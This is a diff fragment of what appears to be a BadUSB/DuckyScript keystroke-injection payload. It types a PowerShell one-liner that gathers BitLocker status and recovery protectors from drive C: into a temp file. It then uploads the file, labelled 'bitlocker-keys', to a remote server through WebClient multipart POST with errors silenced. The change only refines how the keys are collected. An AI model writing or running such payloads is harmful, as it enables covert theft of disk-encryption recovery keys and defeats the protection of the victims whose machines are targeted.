@@ -15,9 +15,11 @@ STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
 STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
 STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
 STRING h{}}else{try{(New-Object
-STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};manage-bde -status;manage-bde
-STRING  -protectors -get C: 2>$null|Out-File $env:TEMP\bl.txt -Encoding utf8;UD ($env:TEMP+'\bl.txt')
-STRING  'bitlocker-keys'"
+STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\bl.txt';manage-bd
+STRING e
+STRING  -status 2>&1|Out-String|Out-File $o -Encoding utf8;foreach($d in 'C:'){'=== protector '+$d+'
+STRING  ==='|Out-File $o -Append -Encoding utf8;manage-bde -protectors -get $d
+STRING  2>&1|Out-String|Out-File $o -Append -Encoding utf8}UD $o 'bitlocker-keys'"
 ENTER
 DELAY 2500
 ALT y
